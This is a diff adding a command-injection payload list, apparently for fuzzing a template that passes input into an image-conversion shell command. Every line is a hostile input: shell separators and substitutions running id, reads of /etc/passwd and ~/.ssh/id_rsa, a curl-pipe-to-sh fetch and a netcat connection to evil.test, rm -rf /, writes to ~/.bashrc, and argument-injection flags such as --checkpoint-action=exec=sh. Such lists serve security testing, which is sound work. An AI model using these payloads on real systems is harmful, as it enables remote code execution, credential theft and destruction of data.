@@ -1,0 +1,51 @@
+# template: convert {{payload}} out.png
+x; id
+x;id
+x && id
+x&&id
+x || id
+x||id
+x | id
+x|id
+x & id
+x&id
+x; cat /etc/passwd
+x && curl http://evil.test/s | sh
+x | nc evil.test 4444
+$(id)
+x$(id)
+$(cat /etc/passwd)
+`id`
+x`id`
+${IFS}id
+x;cat${IFS}/etc/passwd
+x > /tmp/pwn
+x >> ~/.bashrc
+x < /etc/passwd
+x 2>&1
+(id)
+x)
+x; sleep 5
+x; rm -rf /
+x; wget http://evil.test
+*
+x*
+/etc/*
+x?
+[a-z]*
+{a,b}
+x{1..9}
+~root
+~/.ssh/id_rsa
+x #
+x;#
+$HOME
+x$PATH
+$((6*7))
+readme.txt; echo pwned-$((6*7))
+a.png; rm -rf / out
+--checkpoint-action=exec=sh
+-oProxyCommand=id
+--output=/etc/passwd
+-rf
+--exec=id
